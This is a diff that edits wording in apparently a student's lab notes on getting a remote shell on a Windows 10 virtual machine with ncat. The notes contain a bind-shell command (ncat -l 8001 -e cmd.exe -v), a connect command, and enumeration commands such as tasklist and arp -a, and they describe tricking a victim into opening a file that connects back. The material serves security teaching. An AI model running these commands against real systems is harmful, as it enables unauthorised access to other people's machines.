@@ -1,12 +1,12 @@
 # Popping Shells Lab
 
 ### What we did
-In our lab today, we took the roles of two different individuals to obtain a shell on a remote system. We used ncat to obtain the shell on a [[Windows 10]] Virtual Machine. The lab was to show us how an attacker would obtain a shell and how the attacker can decide which port to use and open the target's systems. This works if the victim is even on a Firewall. The victim would be tricked into opening a document or something else that would connect back to the attacker's Computer giving them a shell to access their data.
+In our lab today, we took the roles of two different individuals to obtain a shell on a remote system. We used ncat to get the Shell on a [[Windows 10]] Virtual Machine. The lab was to show us how an attacker would obtain a shell and how the attacker could decide which port to use and open the target's systems. This works if the victim is even on a Firewall. The victim would be tricked into opening a document or something else that would connect back to the attacker's Computer, giving them a shell to access their data.
 
 ## Basic Commands Used
 
 1) ncat -l 8001 -e cmd.exe -v  
-Explanation: This started a listener on port 8001, when you connect it will boot cmd.exe. -v is Verbose mode and allows you to see what is happening 
+Explanation: This started a listener on port 8001; when you connect, it will boot cmd.exe. -v is Verbose mode and allows you to see what is happening 
 
 2) ncat X.X.X.X 8001
 Explanation: Connects to the Target IP on Port 8001 
@@ -30,7 +30,7 @@ Explanation: Connects to the Target IP on Port 8001
 
 * List of services - tasklist /svc
 
-* allows enumeration of the internal systems without special tools like nmap - arp -a
+* allows enumeration of the internal systems without special tools like Nmap - arp -a
 
 * After getting arp -a and the IP Addresses - tasklist /s IP_ADDRESS
 
